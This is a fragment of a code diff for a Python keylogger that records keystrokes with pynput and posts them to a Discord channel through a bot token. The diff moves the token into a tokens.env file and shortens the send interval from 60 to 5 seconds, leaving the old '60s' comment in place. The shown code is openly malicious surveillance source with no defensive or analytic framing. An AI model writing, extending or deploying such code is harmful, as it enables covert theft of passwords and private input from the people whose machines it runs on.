@@ -7,9 +7,10 @@ from pynput import keyboard
 import functools
 
 # Replace with your bot token and channel ID
-token_list = open("C:/Users/Yusuf/work/pyth/HOME/.idea/tokens/messenger_pigeon.txt","r")
+token_list = open("tokens.env","r")
 token_list = token_list.readlines()
-token_list = token_list[0].split()
+token_list = [carrier.strip() for carrier in token_list]
+#token_list = token_list[0].split()
 token_list[1] = int(token_list[1])
 DISCORD_TOKEN = token_list[0]
 CHANNEL_ID = token_list[1]  #Channel ID can be altered in token file
@@ -29,7 +30,7 @@ async def on_ready():
     await channel.send(f'{client.user} is in flight')
     print(f'{client.user} is in flight')
     while True:
-        time.sleep(60) #should sleep for 60s
+        time.sleep(5) #should sleep for 60s
         message=""
         while key_log!=[]:
             if key_log[0]=='[space]':
